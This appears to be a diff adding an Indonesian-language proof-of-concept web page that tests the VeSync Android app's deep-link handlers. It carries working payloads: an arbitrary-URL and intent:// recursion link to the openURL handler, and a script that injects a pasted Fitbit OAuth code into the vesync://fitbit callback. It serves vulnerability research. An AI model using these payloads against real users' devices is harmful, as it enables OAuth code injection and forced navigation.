@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>VeSync Deep Link PoC</title>
+<style>
+  body { font-family: system-ui, sans-serif; background: #111; color: #eee; padding: 20px; }
+  h1 { font-size: 20px; color: #f55; }
+  h2 { font-size: 16px; margin-top: 28px; color: #8cf; }
+  a.btn, button { display: block; background: #333; border: 1px solid #666; color: #fff;
+    padding: 14px; margin: 10px 0; border-radius: 8px; text-decoration: none;
+    font-size: 15px; text-align: center; }
+  a.btn:active { background: #555; }
+  input { width: 100%; box-sizing: border-box; padding: 12px; margin: 8px 0;
+    background: #222; color: #fff; border: 1px solid #555; border-radius: 8px; font-size: 14px; }
+  code { background: #222; padding: 2px 6px; border-radius: 4px; font-size: 13px; }
+  .note { color: #999; font-size: 13px; line-height: 1.5; }
+</style>
+</head>
+<body>
+<h1>VeSync Deep Link PoC</h1>
+<p class="note">Halaman uji untuk deep link handler VeSync (Android). Tap tombol dengan VeSync terinstall.</p>
+
+<h2>1) /openURL — arbitrary URI launch</h2>
+<a class="btn" href="vesync://link/openURL?webUrl=https://example.com/">Tap: openURL → example.com</a>
+<a class="btn" href="vesync://link/openURL?webUrl=intent://scan/#Intent;scheme=vesync;package=com.etekcity.vesyncplatform;S.webUrl=https%3A%2F%2Fexample.com%2F;end">Tap: openURL → intent:// recursion</a>
+<p class="note">Ekspektasi vuln: VeSync membuka URL tersebut di browser tanpa allowlist.
+Kalau aman: diblokir / tidak terjadi apa-apa.</p>
+
+<h2>2) Fitbit OAuth callback (vesync://fitbit)</h2>
+<input id="code" placeholder="Paste Fitbit authorization code di sini">
+<a class="btn" id="fitbitLink" href="vesync://fitbit">Tap: kirim code ke VeSync</a>
+<p class="note">Code didapat dari URL Fitbit authorize (lihat instruksi chat).
+Tanpa pending request dari app, code tetap diproses = bug.</p>
+
+<script>
+document.getElementById('fitbitLink').addEventListener('click', function (e) {
+  var c = document.getElementById('code').value.trim();
+  if (!c) { e.preventDefault(); alert('Isi code dulu'); return; }
+  this.href = 'vesync://fitbit?code=' + encodeURIComponent(c);
+});
+</script>
+</body>
+</html>
